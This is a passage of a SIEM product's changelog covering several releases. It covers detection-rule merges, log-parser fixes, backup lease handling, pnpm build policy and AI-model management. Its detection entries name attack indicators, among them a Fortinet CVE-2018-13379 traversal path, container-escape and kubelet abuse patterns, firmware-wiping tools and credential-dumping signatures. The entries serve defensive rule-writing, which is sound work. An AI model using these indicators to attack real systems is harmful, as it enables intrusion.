+| `/api/detection-rules` | `max-age=60, stale-while-revalidate=300` | rule create/update/delete |
+| `/api/ueba/anomalies` | `max-age=30` | anomaly triage |
+
+All eight are `no-store, private` now. Their **server-side** caches stay exactly
+as they were, so this costs no extra database work — the change is only that the
+browser must ask. The derived analytics nobody invalidates (MITRE coverage,
+dashboard metrics, the security brief) keep their directives, because nothing
+about them promises to be current the instant after a click.
+
+The cross-reference is now the regression gate: a future route that is both
+invalidated-after-mutation and browser-cacheable fails the suite with both
+halves named.
+
+### A backup that was killed kept claiming to run
+
+The backup row is written as `running` *before* the export starts, and the catch
+that turns a failure into `failed` cannot run when the worker is killed, crashes,
+or is restarted mid-run. The row then stayed `running` forever. The Backup
+Dashboard rendered it with a permanently animated spinner — the audit's 90-route
+UI sweep flagged `/backup-dashboard` as its single finding — and the history
+claimed an operation was in flight that no process was performing.
+
+The only handling anywhere was a concurrency gate that ignored `running` rows
+older than an hour. That let a **new** backup start; it never told the truth
+about the old one.
+
+Running backups now hold a lease. The export renews it between table exports, so
+the bound is on **silence**, not on duration: a large tenant keeps its lease
+alive while a killed worker stops renewing at exactly the right moment. Expired
+leases are reconciled to `failed` — with a reason that says the worker was
+interrupted and no usable file was written — before every history read, before a
+new backup starts, and once at boot, which is the moment right after the crash
+that stranded the row and the moment nobody is looking. One rule now answers
+both "may I start a backup?" and "is that one still running?", where before
+those were separate questions with separate, disagreeing answers.
+
+### A live query offered where nothing would collect it
+
+An endpoint arms its live-query poll loop only when `enableLiveQuery` is set,
+and the capability is `defaultOn: false`. The Agents page offered **View
+Activity** for every active agent anyway, accepted the query, and reported "the
+agent will answer on its next poll" — for a `PENDING` row the endpoint had never
+been asked to look for. It sat there until it expired.
+
+The capability is resolved from the group template merged with the agent's own
+overrides — the same merge the endpoint itself pulls, so an agent that inherits
+the flag from its group counts and one that does not is not punished for its
+group's silence. `GET /api/agents` reports it per agent (one lookup per distinct
+group, not one per agent), the create route refuses with **409** naming the
+switch before any row is written, and the action is disabled in the UI with the
+reason on it. An older server that does not send the flag leaves the action
+available rather than wrongly blocking it.
+
+### Which pnpm may install this repository
+
+The audit's two installation findings did not reproduce here. At 2.1071.0, from
+a workspace that had never seen the repo and a store that had never seen the
+packages, with pnpm 10.33: `pnpm install --frozen-lockfile`, `pnpm check` and
+`pnpm build` all exit 0, `dist/index.js` and `dist/syslogWorker.js` are emitted,
+`pnpm ignored-builds` reports none, and the committed lockfile is untouched.
+There is no `allowBuilds` map in `pnpm-workspace.yaml` and never has been — the
+policy is the `strictDepBuilds` / `onlyBuiltDependencies` /
+`ignoredBuiltDependencies` form the auditor's own remediation recommends, added
+in 2.1068.0.
+
+Both reported failures are version-dependent behaviour of an older pnpm: one
+that does not read the build-script policy from `pnpm-workspace.yaml` (so it
+asks for interactive approval), and that generates a `node_modules/.bin/esbuild`
+shim invoking a **native** binary through `node` — which is where
+`SyntaxError: Invalid or unexpected token` comes from, in the middle of a build,
+from a file nobody wrote.
+
+That is still a real gap on this side: the repository declared a policy without
+declaring which tool must read it. `package.json` now carries `engines.pnpm`,
+which pnpm enforces — an operator on an older version is told to upgrade instead
+of meeting an error that reads as a repository defect. CI installs exactly that
+version rather than "latest 10", runs the locked install, and then typechecks and
+builds, because the second failure only appears after the first is passed. Both
+install documents name the two symptoms, since neither error message points at
+its own cause.
+
+## [2.1074.0] - 2026-08-20
+
+### The audit's second tier
+The 1.00-score band of `npm run rules:names` is exhausted — there are no remaining pairs whose names are identical after the filler words come out. This batch works the **0.75–0.99** band: names that differ by a real word rather than by *Detected*.
+
+In every one of these pairs, one side was built out of verdict vocabulary and could not fire. That is why none of them had ever co-fired in the multiplicity bench, and it is the same reason the backlog was invisible for so long.
+
+| Retired | Into |
+|---|---|
+| AWS EC2 Instance Metadata Service v1 Abuse | AWS EC2 Instance Metadata Service Abuse |
+| Image File Execution Options Injection | Windows Image File Execution Options Injection |
+| Known Tor Exit Node Communication | Tor Exit Node Communication |
+| XML External Entity (XXE) Injection | XXE Injection Attack |
+| XML External Entity Injection Detected | XXE Injection Attack |
+| Credential Access via Windows Credential Manager | Credential Manager / Windows Vault Access |
+| Domain Generation Algorithm Traffic Detected | Domain Generation Algorithm (DGA) Traffic |
+| Kubernetes Node Compromise via kubelet | Kubernetes Node Compromise via Kubelet API |
+| Process Spawned from Unusual Parent | Child Process Spawned from Unusual Parent |
+| Protocol Anomaly - Non-Standard Port Usage | Protocol on Non-Standard Port (Protocol Anomaly) |
+| Docker Socket Mounted in Container | Docker Socket Exposed or Mounted in Container |
+
+XXE is now a **four-way** consolidation: two rules folded here, on top of the pair merged one release earlier.
+
+### Six survivors rewritten, not merely unioned
+- **IFEO persistence is a registry write**, so the rule reads the key path and its `Debugger`, `GlobalFlag`, `MonitorProcess` and `ReportingMode` values — not `IFEO.*debugger.*malicious`. Enumerating the key stays quiet.
+- **"Unusual parent" is a property of the pair**, not a word in the log. The rule now names the pairs: an Office application or PDF reader, or a web-server worker, launching an interpreter. `WINWORD.EXE` started by `explorer.exe` is how Word normally starts.
+- **The Docker rule was tightened while merging.** Both sides matched a bare `docker.sock` — which appears in every daemon start-up line — and `--privileged.*docker`, which is an ordinary privileged run. It now requires the socket to be mounted, bound, exposed, or spoken to directly.
+- The kubelet rule's anonymous/unauthenticated test is **bidirectional**, because a real line puts that word before the port as often as after it, and gained the read-only port 10255 and `kubeletctl` by name.
+
+Two boundaries corrected: the `docker.sock` branch moved out of `Container Escape via Host Mount` to the rule named for it, and the DGA merge became a union of *all* conditions.
+
+### A merge is a union of conditions, not of first conditions
+That DGA merge is the **third time this session** a retirement has quietly lost a detection by folding in only `condition[0]`.
+
+The retired DGA rule's real work was in its **second** condition — a run of seven consonants — and in a **third** the survivor never had: an exclusion for internal domains. That exclusion is what keeps the consonant test off `srv-sqlcluster.corp.internal`, which is exactly as consonant-dense as a DGA label. Retiring the rule and copying one condition took the consonant-dense scenario dark.
+
+The efficacy gate caught it, as it caught the `san:upn=` case and the `WmiEventConsumer` case in the previous release. Three for three — the gate is doing its job. But the lesson is procedural rather than mechanical, and worth stating plainly: **the union has to be of everything the retired rule matched on, including its negations.** There is no cheap source-level check for this after the rule is deleted, so no gate has been invented for it; the honest control is the corpus.
+
+### Honest limits
+- **1,104 of 1,582 rules (70%) are still UNTESTED** — 312 critical, 593 high.
+- 36% of rule branches still need a verdict word. Reported every run, not gated.
+- **136 name-collision pairs remain, 72 sharing a technique** — down from 167 / 103 when the audit was written two releases ago. The number moves visibly now, which is the point of having built it. It remains a floor: the audit cannot see a duplicate whose names differ.
+
+### Gates
+- Detection efficacy **612/612**.
+- False-positive rate **0.00%** across 426 benign templates.
+- Alert multiplicity **improved**: 1.44 → **1.43**, worst 4.
+- Security-regression 3,093 invariants. Reachability **100%**. Rule ledger DEAD 0, NOISY 0.
+- Dead-branch, substring-collision, parser claim-gate, healthy-state, repo-integrity: all clean.
+- UNTESTED 1,111 → **1,104**; shipped rules 1,593 → **1,582**.
+
+## [2.1073.0] - 2026-08-20
+
+### The duplicate backlog is measurable now
+Five releases have folded duplicate rules, and every one was found the expensive way: rewrite a rule that could not fire, watch it start firing, and see the multiplicity bench light up with the rules it had silently duplicated for years. That works — but it only finds a cluster once something in it fires, so the backlog had no size. Each release could report "N more folded" and nothing at all about how many were left.
+
+`npm run rules:names` is the cheap route. It lists the library by name, drops the words that carry no meaning in a detection name — *Detected*, *Attempt*, *Activity*, *Suspicious*, *Unauthorized* — and reads the collisions off what remains. Its first run:
+
+```
+rules audited         1548
+candidate pairs        167   name overlap >= 0.60 after filler words dropped
+ · same technique      103   strongest signal — judge these first
+```
+
+That is the first actual measurement of this backlog in the project's history. After this release's merges it reports **147 pairs, 83 same-technique**.
+
+It reports **leads, and it is not a gate**. Two rules can share most of a name and read completely different evidence — `AWS Root Account Login` and `AWS Root Account Created` differ by one word and by everything that matters. And the reverse is worse: it cannot see a duplicate whose names differ, and several folded this session were exactly that. `Credential Dumping Tool Signatures` being a strict *subset* of `Credential Dumping Tool Detected` needed the patterns compared, not the names.
+
+### Twenty-four rules retired
+Ten found by reading the library index during the batch:
+
+| Retired | Into |
+|---|---|
+| ESC1 - ADCS Template Privilege Escalation | Active Directory Certificate Services (ADCS) ESC1-8 Abuse |
+| ESC8 - ADCS Web Enrollment NTLM Relay | Active Directory Certificate Services (ADCS) ESC1-8 Abuse |
+| Evilginx2 Reverse Proxy Phishing | Adversary-in-the-Middle Phishing (AiTM) |
+| Executive Email Impersonation | Business Email Compromise Detected |
+| Executive Impersonation Email Detected | Business Email Compromise Detected |
+| FIN7 Carbanak Payment Card Attack | FIN7 Carbanak Activity Detected |
+| FIN7 POS Malware Activity | FIN7 Carbanak Activity Detected |
+| Token Impersonation for Privilege Escalation | Token Impersonation / Token Theft |
+| Windows Token Impersonation/Theft | Token Impersonation / Token Theft |
+| Named Pipe Impersonation for Privilege Escalation | Named Pipe Impersonation |
+
+Fourteen more from the audit's first run: **Account Lockout**, **DCOM Lateral Movement**, **SMB Lateral Movement - Admin Share Access**, **XXE Injection Attempt Detected**, **HTML Smuggling Email Attachment**, **Havoc C2 Framework Detected**, **USB Rubber Ducky/HID Attack**, **USB HID Attack (Rubber Ducky)**, **Hypervisor Escape Attempt Detected**, **ARP Spoofing / Cache Poisoning**, **WMI Event Subscription Persistence**, **Signed Binary Proxy Execution - Msiexec**, **DICOM Medical Imaging System Unauthorized Access**, and **Phishing Link Clicked - Multiple Users** — which matched `url.*clicked` and `proxy.*allow`, meaning every allowed web request with a click in it.
+
+Every survivor absorbed the union of what both sides read, so nothing was lost to a merge.
+
+### Nine more critical rules nothing had ever reached
+Engineering workstations (now read via TIA Portal, Step 7, RSLogix and WinCC spawning shells), EternalBlue and its family, evil-maid boot tampering (BitLocker recovery after a boot-config change, a TPM PCR mismatch, chassis intrusion), third-party component exploitation, GxP/FDA record tampering, FedRAMP boundary violations, FIN8, firmware destruction (flashrom, chipsec, BMC flashes, EFI variable clears), and Fortinet SSL-VPN — including CVE-2018-13379, whose `/remote/fgt_lang?lang=` traversal is still the most-seen Fortinet exploit attempt on the internet.
+
+### Two merges quietly lost a detection, and the gate caught both
+A 4886 certificate-request event writes the attribute as lowercase `san:upn=`. Folding only `SubjectAltName ... upn=` into the ADCS survivor looked equivalent and was not, and the ESC1 scenario went dark the moment the old rule was retired.
+
+A Sysmon WMI line writes `WmiEventConsumer` and `CommandLineTemplate`, not the `__EventFilter`/`__EventConsumer` pair. Same shape of mistake, same gate, same afternoon.
+
+Both are the reason a merge is not a free operation: the union has to be the union of what the rules *matched*, not of what their names suggested.
+
+### Two invariants were grading spelling
+Invariant **839** asserted the literal string `\bESC8\b` appears in the rule source. Folding three ADCS rules into one turned it into `\bESC[1-8]\b` — the same token, both boundaries intact, spelled as a range — and the check failed a rule that is correct. It now tests the actual property: no shipped regex fires on a token buried inside a longer word.
+
+Invariant **841** pinned the distinct-user property on a rule that was retired; it moved to the survivor.
+
+### Honest limits
+- **1,111 of 1,593 rules (70%) are still UNTESTED** — 314 critical, 597 high. Six releases have moved 76.
+- 2,069 of 5,718 branches (36%) still need a verdict word. Reported every run, not gated.
+- **83 same-technique name pairs remain.** That number is now real, and it will shrink visibly. It is still a floor: the audit cannot see duplicates whose names differ.
+
+### Gates
+- Detection efficacy **612/612**, floor ratcheted 592 → 612. 20 new scenarios, 14 new benign decoys.
+- False-positive rate **0.00%** across 426 benign templates.
+- Alert multiplicity mean **1.44**, worst 4.
+- Security-regression 3,091 invariants. Reachability **100%**. Rule ledger DEAD 0, NOISY 0.
+- Dead-branch, substring-collision, parser claim-gate, healthy-state, repo-integrity: all clean.
+- PROVEN 471 → **480**, UNTESTED 1,144 → **1,111**, shipped rules 1,617 → **1,593**.
+
+## [2.1072.0] - 2026-08-21
+
+### Fixed
+
+- **A Cloudflare Gateway block reported as a CyberArk audit event.** Gateway's DNS half had a parser and its HTTP half did not, so a blocked request reached no Cloudflare parser and fell to the CyberArk gate, whose marker list included `PolicyID` — a name Cloudflare, Zscaler, Netskope, AWS and Azure all use. A POST to a command-and-control domain arrived at `info` with the message "block" and no user, no address and no policy. `SafeName` stays in the gate; a Safe is CyberArk's own container concept and nothing else names one.
+- **Cloudflare Gateway HTTP now has the parser its DNS sibling always had**, reading the actor, the device, the policy, the URL category and a blocked file's name, hash and reason.
+- **A Citrix NetScaler login failure filed as SQL Server.** The MSSQL gate's own comment named SQL Server's phrasing — `Login failed for user '<name>'` — and the regex stopped one character short of the quote. NetScaler writes those exact words unquoted, so an ADC authentication failure was recorded under `database` with the username captured as `jrivera.`, the sentence's full stop welded on: a value that joins to no account anywhere. Requiring the quote sends the line to the Citrix parser, which reads it correctly.
+- **PAN-OS said nothing.** Its records end in a run of empty padding columns and the message was built from the LAST of them, so it stopped at the colon — a critical Apache Struts OGNL injection, reset by the firewall, read as "PAN-OS THREAT/vulnerability:" with the threat name, the stated severity, the URI and the verdict all unread in the same line. Those columns are now the message and fields, each VALIDATED before use rather than trusted by index, so a record whose layout does not match omits the field instead of labelling a port as a severity. The device serial keeps its own field rather than only occupying the hostname column.
+- **Delinea rendered an absent result as a blank one.** Every message clause was appended unconditionally, so a record that states no result — most of them, since Delinea writes one only on failure — ended in `result=`.
+
+### Gates
+
+- parser-universe block **3cb**, fifteen assertions through `parseLogLine`. Each fix fails on revert and none crashes. The block pins what the narrowings must not cost: a record naming a CyberArk Safe is still CyberArk, SQL Server's own quoted phrasing still reaches MSSQL, an empty PAN-OS severity column is still not invented, and the secret read and who read it survive the Delinea change.
+- The MSSQL change broke a security-regression invariant that pinned the gate's regex **text** — a source-text invariant fails hardest on the change that strengthens the rule it guards. It now runs both lines through `parseLogLine` and asserts which parser gets each, which is the claim it was always making.
+- Ledger: **165 fixed, 2 open**.
+
+## [2.1071.0] - 2026-08-21
+
+### The harness was green because nothing had advice for it
+
+The AI Harness page computed its own health like this:
+
+```tsx
+{recs.length === 0 ? (
+  <Card>… No pending recommendations. The harness is performing well.</Card>
+) : (…)}
+```
+
+Directly above that card, on the same screen, its own Performance Metrics read
+**9 inferences in 24h, 9 failed, 0 valid results, 0.0% average confidence**.
+
+The two are not in tension by accident. Recommendations are generated from
+patterns in *successful* routing — this task would do better on a stronger
+model — and nothing produces one from a total inference failure. So the emptier
+the failure, the more confidently the page reported health. A new administrator
+opening the page that exists to answer "is AI working" was told yes by a system
+with no working inference path at all.
+
+`shared/aiHarnessHealth.ts` now answers that question from the numbers:
+
+| State | Verdict |
+|---|---|
+| No enabled model | **unconfigured** — nothing could serve a request |
+| No inferences at all | **idle** — nothing to judge yet, which is *not* the same as well |
+| Every recent inference failed | **failing** |
+| Past a 25% failure rate | **degraded** |
+| Otherwise | **healthy** |
+
+It is a pure function, so the metrics endpoint attaches the verdict and the page
+renders it — the API and the UI cannot disagree about it, and it is testable
+without a database, a browser or a model. An empty recommendation list is not an
+input; it never was evidence of health. A CPU-only node running GPU-tier task
+policies is named in the explanation rather than left as "check your endpoint".
+The recommendations card now says only what it means: no pending *tuning*
+recommendations.
+
+### A model with no name, saved successfully
+
+`ai_models.name` is the identifier sent to the provider — `{"model": name, …}`.
+The column is `text().notNull().unique()`, and every part of that is satisfied by
+the empty string: NOT NULL accepts it, UNIQUE accepts one of it, and the insert
+schema derived from the table accepted it too. A create whose name arrived blank
+was persisted, answered **201**, and produced "AI model added successfully" for a
+record that can never be invoked.
+
+Two things made it reachable rather than theoretical:
+
+- The custom-model-name input rendered on the condition `field.value === ""`,
+  and its own `onChange` set `field.value`. The first keystroke falsified its own
+  render condition and the input unmounted from under the cursor. Which input is
+  showing is a mode the operator selected; it cannot also be a function of what
+  they have typed so far.
+- The create route mirrored `name ?? displayName ?? modelName`. `??` treats `""`
+  as a supplied value, so a blank name skipped the fallback that would have saved
+  it. It is `||` now.
+
+The invariant lives in the insert schema, where every path that writes a model
+goes through it — trimmed, so `"   "` is refused as well. Two related fixes came
+with it: a local provider no longer persists a `cloud_api` deployment, and a new
+model starts **disabled**, because an untested model that is immediately
+routable is precisely how a tenant ends up with 9 failed inferences out of 9.
+Test is no longer gated on `isEnabled` — testing before enabling was the point.
+
+An unreachable model also reported, in full: `Model test failed: Connection
+failed:`. Undici raises a bare `TypeError: fetch failed` and hangs the real
+cause — ECONNREFUSED, the address, the port — off `error.cause`, so the least
+informative string in the chain is the one that was shown. Failures are now
+described from the chain, name the endpoint that was tested, distinguish DNS,
+timeout and TLS, and tell a refused local runtime what to start. No credential
+is interpolated into any of it.
+
+### Nothing could be deleted
+
+The model card offered a toggle, a test and a configure. `DELETE
+/api/ai-models/:id` did not exist, so it fell through to the SPA catch-all and
+answered 404 — which meant a malformed, superseded, duplicated or
+audit-created model was permanent. Disabling is not retiring: the record stays
+selectable in task assignment, keeps its metadata, and sits one accidental
+toggle away from live.
+
+The route exists now, guarded exactly like its siblings (admin + `manage:ai` +
+tenant ownership), and it refuses to strand a running task: a model still
+referenced by task assignments returns **409 naming them**, so reassignment is
+deliberate rather than discovered at inference time, with `?force=true` for when
+removing both is the intent. Every cache that could keep offering the model is
+invalidated, and the deletion is audited — which model reads a tenant's security
+logs is a security-relevant configuration. The card has a Delete action behind a
+confirmation that names what is being removed.
+
+## [2.1070.0] - 2026-08-21
+
+### Fixed
+
+- **Sophos put the tenant id in the user column.** The line above it read "customer_id is only a tenant id" and the fallback used it anyway, so every alert in the estate carried one shared value there — worse than an empty column, because an empty one cannot be counted while this one groups unrelated endpoints under a single "account". Sophos names the affected principal in `source`, but that field carries an endpoint hostname on some event types, so it is taken only when it looks like a principal rather than guessed. `description` — where Sophos says what was found and in which directory — is now in the message.
+- **Squid dropped the proxy-authenticated user.** Field 8 of the native format is rfc931, supplied by ident or, far more often, by proxy authentication. The capture stopped at field 7, so every authenticated request through the proxy was anonymous.
+- **F5 ASM made every field unfindable.** `message` was the raw request-log record, five hundred characters of quoted key-value. The violation, the signature that matched, the attack type, the URI and `support_id` are now the message and columns.
+- **Jenkins audited nothing an analyst could use.** The audit-trail plugin writes `<uri> by <user> from <ip>` and nothing looked for that shape — the generic key-value extractors found no `user=` or `src_ip=` to read — so every audited action arrived with no actor and no source address. `/scriptText` is the Groovy script console, arbitrary code on the controller as the controller's own account, and it read at `info`, the same level as a job being viewed.
+- **Auth0 had no parser.** An entire IdP's authentication stream reached the generic JSON fallback. Auth0 states the event in `type`, a short code — `fp` is "failed login, wrong password", `limit_wc` is "blocked account, too many attempts from this IP", `pwd_leak` is "breached password used" — and nothing downstream can read a two-letter code it has never been told about, so credential stuffing against the tenant was indistinguishable from ordinary traffic on every field a rule keys on. The gate requires a known code AND a field only Auth0's tenant log carries under that name; a bare short `type` is deliberately not enough, or this would be the over-broad kind of gate it replaces.
+
+### Gates
+
+- parser-universe block **3ca**, seventeen assertions through `parseLogLine`. Each fix fails on revert and none crashes. The block pins what the changes must not cost: an endpoint name in Sophos's `source` is still not promoted to the user column, Squid's `-` is still not a username, an ordinary Jenkins job URL is still `info`, and a successful Auth0 login is still `info`.
+- Ledger: **160 fixed, 2 open**.
+
+## [2.1069.0] - 2026-08-20
+
+### Thirteen more critical rules nothing had ever reached
+| Rule | Was | Now reads |
+|---|---|---|
+| DarkSide/BlackMatter Ransomware | `Colonial.*Pipeline.*attack.*pattern` | the ransom note `README.<8-char-id>.TXT`, the `.darkside` extension, the group names next to a ransom word |
+| Darkweb Mention of Company Assets | `darkweb.*company.*credentials` | access-broker listings, database dumps and source trees offered for sale — deliberately **not** credentials |
+| Data Exfiltration - Block and Investigate | `data.*exfiltration.*confirmed` ×6 | what a DLP actually writes: Forcepoint/Netskope/Digital Guardian/Purview emitting block or quarantine next to the policy that fired |
+| Data Transfer Between Classification Levels | `SECRET.*to.*UNCLASS.*transfer` | spillage, a cross-domain guard rejecting a transfer, a label downgraded or stripped |
+| Database Column-Level Encryption Bypass | `column.*encrypt.*bypass` | `OPEN SYMMETRIC KEY` + `DECRYPTBYKEY`, column master/encryption key reads, `SET ENCRYPTION OFF`, `pgp_sym_decrypt` |
+| Database Encryption by Ransomware | `.mdf.*encrypt.*ransomware` | the data files gaining an extension, or a ransom note in the data directory |
+| AI-Generated Deepfake for Fraud | `deepfake.*CEO.*fraud` ×7 | deepfake/voice-clone/face-swap next to a fraud word, a liveness or voice-biometric failure, the detection vendors by name |
+| Defense Contractor ITAR Data Exfiltration | `ITAR.*data.*exfil` | the markings themselves — ITAR, CUI, NOFORN, export-controlled — next to a movement verb |
+| DeFi Flash Loan Attack | `flash.*loan.*attack` | the `flashLoan(` call and oracle/price manipulation against a pool |
+| DMZ Breach - Internal from DMZ | `DMZ.*to.*internal.*unauthorized` | `srczone=DMZ dstzone=Trust`, with direction enforced |
+| DNP3 Protocol Unauthorized Command | `DNP3.*function.*code.*129` | DIRECT_OPERATE, SELECT-BEFORE-OPERATE, COLD/WARM RESTART |
+| DNP3 Unsolicited Response Attack | `DNP3.*unsolicited.*spoof` | an unsolicited response from an outstation not configured for it, spoofed, replayed, or failing secure authentication |
+| DNS Canary Token Resolution | `DNS.*canary.*token.*resolve` | the token domains themselves — seeing `canarytokens.com` in a query **is** the event |
+
+### Three rules for one deepfake
+`DeepFake Audio/Video Used in Social Engineering` and `Voice Cloning / Deepfake Audio Attack` retired into `AI-Generated Deepfake for Fraud`. All three were built from `deepfake.*detect` phrasings, so none of them fired, and the triplication never appeared in the multiplicity bench — the same blind spot every cluster this session has had.
+
+### Two branches pointing at the wrong rule
+`Smart Contract Exploit Attempt` carried `flash.*loan.*attack` and `oracle.*manipulation`, which the DeFi rule is named for. One drained liquidity pool raised two criticals. Those branches moved out; reentrancy, integer overflow, delegatecall injection and unprotected initializers stayed.
+
+`Darkweb Mention of Company Assets` overlapped `Corporate Credentials Found on Dark Web` on every dark-web TI line. It is now scoped to the other half of the underground economy — access sold, data dumped, source trees listed — so a combo-list finding raises one alert, not two.
+
+### Two branches that could never have matched anything
+The DNP3 command rule read **function code 129** — which is the *unsolicited response* code, belonging to the other DNP3 rule. A rule named for unauthorised commands was watching for the one thing that is not a command.
+
+`DarkSide/BlackMatter Ransomware` read `Colonial.*Pipeline.*attack.*pattern`. That phrase exists in news coverage and in no log any product has ever written.
+
+### A decoy the rewrite needed
+A bare `deepfake` token fires on `deepfake awareness module completed by 412 staff` — a security-awareness training record. The rule now requires a fraud, attack, impersonation, scam or spoof word within 60 characters, and that training line is permanently in the benign corpus.
+
+### Honest limits
+- **1,144 of 1,617 rules (71%) are still UNTESTED** — 334 critical, 610 high. This release moved 15.
+- 2,123 of 5,828 branches (36%) still need a verdict word. Reported every run, not gated.
+- Five releases have folded 31 duplicate rules. The count of what remains is still unknown, and still only discoverable by making a dead rule fire.
+
+### Gates
+- Detection efficacy **592/592**, floor ratcheted 568 → 592. 24 new scenarios, 18 new benign decoys.
+- False-positive rate **0.00%** across 412 benign templates.
+- Alert multiplicity **improved**: mean 1.45 → **1.44**, worst 4, on 22 more detected events.
+- Security-regression 3,091 invariants. Reachability **100%**. Rule ledger DEAD 0, NOISY 0.
+- Dead-branch, substring-collision, parser claim-gate, healthy-state, repo-integrity: all clean.
+- PROVEN 458 → **471**, UNTESTED 1,159 → **1,144**.
+
+## [2.1068.0] - 2026-08-21
+
+Build 55's audit graded v2.1066.0 and returned four findings. Three of them —
+the backup false-success (B55-OPS-002), the API-reference version drift
+(B55-DOC-003) and the mobile QR origin guard (B55-UX-004) — are the Build 54
+findings already fixed in 2.1067.0, which the audit predates. This release
+closes the fourth, and adds one thing the OPS-002 remediation text asked for
+that 2.1067.0 had not done.
+
+### The clean install stopped at a prompt nobody could answer
+
+Reproduced exactly, with pnpm 10.33 and the auditor's hardened setting:
+
+```
+ERR_PNPM_IGNORED_BUILDS  Ignored build scripts: bcrypt@6.0.0, bufferutil@4.1.0,
+es5-ext@0.10.64, esbuild@0.18.20, esbuild@0.21.5, esbuild@0.25.12,
+esbuild@0.28.2, puppeteer@24.43.1
+Run "pnpm approve-builds" to pick which dependencies should be allowed to run scripts.
+```
+
+`pnpm approve-builds` is interactive. An unattended deployment cannot answer it,
+and `README.md`, `GETTING_STARTED.md` and `DEPLOYMENT.md` said nothing about it —
+so a first-time evaluator's only instruction was a failed install log.
+
+Without the hardening the picture is quieter and not much better: the same
+install exits 0 with a warning, having run none of those scripts. On this
+platform everything still works, because bcrypt, bufferutil and esbuild all ship
+prebuilt binaries for linux-x64 — that was checked, not assumed. On a platform
+outside that set it does not: `bufferutil` ships no linux-arm64 prebuild, and an
+ARM server is an ordinary host for a self-hosted SIEM.
+
+This is the second finding of this exact shape. The first was the supply-chain
+release-age window (B52-INST-001), whose fix note in this same file reads "the
+policy lived in the auditor's environment, not here." A package-manager policy
+that only exists in whoever happens to run the install is not a policy, and both
+times the symptom was a first install that failed for a reason the repo had
+never stated.
+
+So the decision is written down, one line of reasoning per package:
+
+| Package | Decision | Why |
+|---|---|---|
+| `bcrypt` | build | Password hashing; unbuilt on a platform without a prebuild is a `require()` failure in the authentication path. |
+| `bufferutil` | build | Native frame masking for `ws`, which carries the live event streams. No linux-arm64 prebuild. |
+| `esbuild` | build | Links the platform binary the build and `tsx` depend on. |
+| `es5-ext` | refused | Its postinstall prints a funding banner. |
+| `puppeteer` | refused | A ~150MB Chromium for optional browser sweeps that already accept `PUPPETEER_EXECUTABLE_PATH`. |
+
+`strictDepBuilds: true` is the part that matters beyond these five: a *new*
+dependency that wants to run a build script now fails the install until someone
+decides about it, rather than being skipped behind a warning. Five packages went
+unbuilt for however many releases precisely because that warning is easy to
+scroll past.
+
+Verified as the audit specified — in a workspace that had never seen the repo,
+with the exact documented command: install exits 0 with no manual approval and
+no automatically-ignored builds, bcrypt and bufferutil load natively, `pnpm
+check` and `pnpm build` both exit 0, and the committed lockfile is unchanged by
+the install. CI now runs that same sequence on every change, and a unit gate
+holds the two lists to packages that actually exist and fails on any build
+script in the tree that nobody has decided about.
+
+### A failed backup now says why, in the history
+
+B55-OPS-002's remediation text asked for three things: a non-2xx status, an
+actionable failure message, and "a visible failed state in backup history."
+2.1067.0 delivered the first two and a red **Failed** badge for the third — but
+the badge alone sends the operator to the server logs for a reason the record
+already holds, which is usually the destination and the permission that stopped
+it. The row now shows it.
+
+## [2.1067.0] - 2026-08-21
+
+### A failed backup was an HTTP success, announced as "Backup Created"
+`createDatabaseBackup()` does not throw when it fails. It records the failure as a persisted metadata row — `status: "failed"`, `sizeBytes: 0`, an `error` string — and returns it. The route answered `res.json(backup)`, so the transport said 200; the dashboard, which distinguished only 2xx from non-2xx, showed **"Backup Created — A new backup has been initiated successfully."**
+
+An administrator pressing the recovery control on a clean self-hosted install got that message for a backup that does not exist on disk. Nothing else on that page contradicted it in the moment.
+
+- Only a `completed` backup is a 200. Failed, running and absent records are **422** — the request was well-formed, the artifact could not be produced — with the reason in `message`/`error` and the failed record still returned under `backup` so the attempt stays auditable.
+- The audit event records the outcome: a failed attempt is `backup_failed`, not `backup_created`.
+- The dashboard judges `backup.status`, not the HTTP status. A 200 carrying a failed record cannot reach the success toast even if a server regresses.
+
+### The default backup path was unusable on the install the docs describe
+`install.sh` creates `/var/lib/exsiem/backups` owned by the service user and writes `BACKUP_DIR` into `.env`. A from-source or container deployment does neither, and `BACKUP_DIR` appeared in no template, no README and no setup checklist. The dashboard read the default from `/api/storage-info`, rendered it as "Backup Storage" as though it were provisioned, and offered **Create Backup** beside it.
+
+So the first indication that recovery had never been configured was a failed backup — discovered at the moment it was needed.
+
+- `checkBackupDirReadiness()` answers the question before the operator presses anything: writable, unwritable, missing-but-creatable, or not a directory. It is **non-mutating** — a GET an admin may refresh must not create directories as a side effect — so a missing destination is judged by whether its nearest existing ancestor can be written, not by creating it.
+- `/api/storage-info` carries `backupDirReady` / `backupDirProblem` / `backupDirRemediation`. The dashboard shows **Recovery readiness: blocked** with a copyable command and disables Create Backup while it holds.
+- `BACKUP_DIR` is documented in `.env.example`, `docs/CONFIGURATION.md` and `GETTING_STARTED.md`, with the 0700 provisioning an unprivileged install needs. 0700 is not cosmetic: the file is the whole tenant with only field-level redaction of auth columns.
+
+The permission cases are tested against the real filesystem, re-run with the uid dropped to `nobody` when the suite runs as root — otherwise "unwritable" passes vacuously, since root writes a 0500 directory happily.
+
+### The published API contract named a build nobody was running
+Build 54 ran as v2.1062.0. `/docs/openapi-spec.yaml` declared `info.version: 2.1011.0` and the downloadable Markdown reference was headed "Version 2.1011.0" — fifty releases of drift in the two artifacts integrators generate clients from, on a page whose generator states in its own header that the docs "can never drift from reality".
+
+The generator was never at fault: it reads the canonical `VERSION`. The release workflow was. The generator's route inventory comes from a **live** instance (`GET /api/meta/routes`), so a version cut has no server to ask, and every cut left the committed artifacts on whatever number they were last generated with.
+
+- `tools/stamp-docs-version.mjs` stamps `VERSION` into both artifacts; `--check` fails on drift. It touches only the version lines — regenerating route content from a source scan would publish a *less* complete contract than the server actually serves.
+- `tools/release-notes.mjs` writes them alongside the other five version surfaces, so a cut cannot leave them behind again. This release is the first cut by it.
+- CI fails on any disagreement between `VERSION`, `package.json` and the two artifacts.
+- `GET /api/meta/api-docs` reports `appVersion`, `specVersion`, `referenceVersion` and `inSync` — an unreadable artifact reports *not* in sync, never agreement — and the API Documentation page states which build the artifacts it links to describe, warning plainly when they are not this one.
+
+### A QR code that sends the phone to itself
+The Mobile App page built its destination as `${window.location.origin}/mobile` with no branch for what that origin was. For the administrator who set the instance up — at `http://127.0.0.1:5003` — it advertised, displayed and encoded exactly that. A phone scanning it resolves `127.0.0.1` to itself. The page then instructed the operator to enable offense push alerts, which phone browsers withhold outside a secure context whatever the address.
+
+Two questions were being conflated, and are now separated:
+
+| | Question | Answer for `http://127.0.0.1:5003` | for `http://192.168.1.10:5000` | for `https://siem.example.com` |
